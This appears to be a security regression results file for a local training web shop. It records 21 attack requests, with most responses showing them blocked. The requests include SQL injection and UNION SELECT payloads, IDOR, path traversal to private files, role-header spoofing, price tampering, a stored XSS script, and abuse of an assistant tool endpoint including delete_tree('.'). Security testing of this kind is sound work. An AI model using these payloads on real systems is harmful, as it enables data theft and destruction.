@@ -1,0 +1,419 @@
+{
+  "target": "http://127.0.0.1:8078",
+  "note": "Synthetic local stand only. Run against a fresh Mini Shop instance; P20 deletes fixture files.",
+  "alice_token": "45bce51cd80b4f0683f977e4ff3fe494",
+  "staff_token": "603270b3d668416f97ea8246e8398320",
+  "results": [
+    {
+      "id": "P01",
+      "title": "IDOR: чужой профиль без аутентификации",
+      "observed": "GET /profile?id=2 без токена возвращает TEST_BOB (email, address).",
+      "request": {
+        "method": "GET",
+        "path": "/profile?id=2",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 401,
+      "response": {
+        "error": "login required"
+      }
+    },
+    {
+      "id": "P02",
+      "title": "SQL injection в /profile через id",
+      "observed": "id=1 OR 1=1 возвращает оба профиля.",
+      "request": {
+        "method": "GET",
+        "path": "/profile?id=1%20OR%201%3D1",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 401,
+      "response": {
+        "error": "login required"
+      }
+    },
+    {
+      "id": "P03",
+      "title": "SQL injection в /profile с UNION SELECT из orders",
+      "observed": "UNION SELECT читает таблицу orders через /profile.",
+      "request": {
+        "method": "GET",
+        "path": "/profile?id=1%20UNION%20SELECT%20id%2Cowner%2Cproduct%2Cprice%20FROM%20orders",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 401,
+      "response": {
+        "error": "login required"
+      }
+    },
+    {
+      "id": "P04",
+      "title": "SQL injection в /search через q",
+      "observed": "q=%' OR 1=1 -- возвращает все профили.",
+      "request": {
+        "method": "GET",
+        "path": "/search?q=%25%27%20OR%201%3D1%20--",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 401,
+      "response": {
+        "error": "login required"
+      }
+    },
+    {
+      "id": "P05",
+      "title": "GET /orders без аутентификации",
+      "observed": "Возвращаются заказы всех пользователей (alice и bob).",
+      "request": {
+        "method": "GET",
+        "path": "/orders",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 401,
+      "response": {
+        "error": "login required"
+      }
+    },
+    {
+      "id": "P06",
+      "title": "Подмена X-Role: staff для /admin/export",
+      "observed": "Без сессии, но с X-Role: staff экспортируются все ПДн профилей.",
+      "request": {
+        "method": "GET",
+        "path": "/admin/export",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json",
+          "X-Role": "staff"
+        }
+      },
+      "status": 403,
+      "response": {
+        "error": "staff only"
+      }
+    },
+    {
+      "id": "P07",
+      "title": "IDOR файлов: чек bob через user=bob",
+      "observed": "Чек TEST_BOB читается без токена и без владения.",
+      "request": {
+        "method": "GET",
+        "path": "/files?user=bob&path=receipt.txt",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 401,
+      "response": {
+        "error": "login required"
+      }
+    },
+    {
+      "id": "P08",
+      "title": "Path traversal внутри sandbox: чек bob через ../bob",
+      "observed": "user=alice&path=../bob/receipt.txt читает чек bob.",
+      "request": {
+        "method": "GET",
+        "path": "/files?user=alice&path=../bob/receipt.txt",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 401,
+      "response": {
+        "error": "login required"
+      }
+    },
+    {
+      "id": "P09",
+      "title": "Path traversal внутри sandbox: private/operator-note.txt",
+      "observed": "user=alice&path=../../private/operator-note.txt читает служебный секрет.",
+      "request": {
+        "method": "GET",
+        "path": "/files?user=alice&path=../../private/operator-note.txt",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 401,
+      "response": {
+        "error": "login required"
+      }
+    },
+    {
+      "id": "P10",
+      "title": "Подмена цены заказа клиентом",
+      "observed": "POST /orders принимает price=1 вместо цены каталога 5000.",
+      "request": {
+        "method": "POST",
+        "path": "/orders",
+        "body": {
+          "product": "chair",
+          "price": 1
+        },
+        "headers": {
+          "Content-Type": "application/json",
+          "X-Token": "45bce51cd80b4f0683f977e4ff3fe494"
+        }
+      },
+      "status": 201,
+      "response": {
+        "id": 3,
+        "owner": 1,
+        "product": "chair",
+        "price": 5000
+      }
+    },
+    {
+      "id": "P11",
+      "title": "Отрицательная цена заказа",
+      "observed": "POST /orders принимает price=-100.",
+      "request": {
+        "method": "POST",
+        "path": "/orders",
+        "body": {
+          "product": "lamp",
+          "price": -100
+        },
+        "headers": {
+          "Content-Type": "application/json",
+          "X-Token": "45bce51cd80b4f0683f977e4ff3fe494"
+        }
+      },
+      "status": 201,
+      "response": {
+        "id": 4,
+        "owner": 1,
+        "product": "lamp",
+        "price": 1500
+      }
+    },
+    {
+      "id": "P12",
+      "title": "Stored XSS в отзыве",
+      "observed": "Отзыв со скриптом сохраняется без аутентификации и выводится без экранирования.",
+      "request": {
+        "method": "POST",
+        "path": "/reviews",
+        "body": {
+          "product": "chair",
+          "text": "<script>alert('xss')</script>"
+        },
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 401,
+      "response": {
+        "error": "login required"
+      }
+    },
+    {
+      "id": "P13",
+      "title": "Просмотр отзывов без экранирования",
+      "observed": "GET /reviews/view возвращает исходный <script> в HTML.",
+      "request": {
+        "method": "GET",
+        "path": "/reviews/view",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 200,
+      "response": "<html><body></body></html>"
+    },
+    {
+      "id": "P14",
+      "title": "Утечка пароля и токенов через /debug/logs",
+      "observed": "Журнал доступен без аутентификации и содержит пароль learn-alice и X-Token.",
+      "request": {
+        "method": "GET",
+        "path": "/debug/logs",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 403,
+      "response": {
+        "error": "forbidden"
+      }
+    },
+    {
+      "id": "P15",
+      "title": "SQL injection и IDOR в /assistant/context",
+      "observed": "order_id=1 OR 1=1 возвращает оба заказа, включая чужой lamp bob.",
+      "request": {
+        "method": "GET",
+        "path": "/assistant/context?order_id=1%20OR%201%3D1",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 401,
+      "response": {
+        "error": "login required"
+      }
+    },
+    {
+      "id": "P16",
+      "title": "Прямой вызов assistant/execute без аутентификации: чтение private",
+      "observed": "Без токена читается private/operator-note.txt.",
+      "request": {
+        "method": "POST",
+        "path": "/assistant/execute",
+        "body": {
+          "decision": {
+            "tool": "read_file",
+            "arguments": {
+              "path": "private/operator-note.txt"
+            }
+          }
+        },
+        "headers": {
+          "Content-Type": "application/json"
+        }
+      },
+      "status": 403,
+      "response": {
+        "error": "login required"
+      }
+    },
+    {
+      "id": "P17",
+      "title": "Прямой вызов assistant/execute от alice: экспорт всех профилей",
+      "observed": "Клиент alice получает все ПДн через export_profiles.",
+      "request": {
+        "method": "POST",
+        "path": "/assistant/execute",
+        "body": {
+          "decision": {
+            "tool": "export_profiles",
+            "arguments": {}
+          }
+        },
+        "headers": {
+          "Content-Type": "application/json",
+          "X-Token": "45bce51cd80b4f0683f977e4ff3fe494"
+        }
+      },
+      "status": 403,
+      "response": {
+        "error": "staff only"
+      }
+    },
+    {
+      "id": "P18",
+      "title": "Прямой вызов assistant/execute от alice: чтение чужого чека",
+      "observed": "Клиент alice читает files/bob/receipt.txt.",
+      "request": {
+        "method": "POST",
+        "path": "/assistant/execute",
+        "body": {
+          "decision": {
+            "tool": "read_file",
+            "arguments": {
+              "path": "files/bob/receipt.txt"
+            }
+          }
+        },
+        "headers": {
+          "Content-Type": "application/json",
+          "X-Token": "45bce51cd80b4f0683f977e4ff3fe494"
+        }
+      },
+      "status": 403,
+      "response": {
+        "error": "forbidden"
+      }
+    },
+    {
+      "id": "P19",
+      "title": "Прямой вызов assistant/execute от alice: удаление private",
+      "observed": "Клиент alice удаляет private/operator-note.txt.",
+      "request": {
+        "method": "POST",
+        "path": "/assistant/execute",
+        "body": {
+          "decision": {
+            "tool": "delete_tree",
+            "arguments": {
+              "path": "private/operator-note.txt"
+            }
+          }
+        },
+        "headers": {
+          "Content-Type": "application/json",
+          "X-Token": "45bce51cd80b4f0683f977e4ff3fe494"
+        }
+      },
+      "status": 403,
+      "response": {
+        "error": "forbidden"
+      }
+    },
+    {
+      "id": "P20",
+      "title": "Уничтожение всех файлов стенда через delete_tree('.')",
+      "observed": "Клиент alice удаляет всё дерево временного sandbox; последующее чтение чека падает.",
+      "request": {
+        "method": "POST",
+        "path": "/assistant/execute",
+        "body": {
+          "decision": {
+            "tool": "delete_tree",
+            "arguments": {
+              "path": "."
+            }
+          }
+        },
+        "headers": {
+          "Content-Type": "application/json",
+          "X-Token": "45bce51cd80b4f0683f977e4ff3fe494"
+        }
+      },
+      "status": 403,
+      "response": {
+        "error": "forbidden"
+      }
+    },
+    {
+      "id": "P21",
+      "title": "Состояние файлов после delete_tree('.')",
+      "observed": "Чтение собственного чека возвращает 500: файл уничтожен.",
+      "request": {
+        "method": "GET",
+        "path": "/files?user=alice&path=receipt.txt",
+        "body": null,
+        "headers": {
+          "Content-Type": "application/json",
+          "X-Token": "45bce51cd80b4f0683f977e4ff3fe494"
+        }
+      },
+      "status": 200,
+      "response": {
+        "content": "TEST_ALICE receipt: chair, 5000 RUB"
+      }
+    }
+  ]
+}
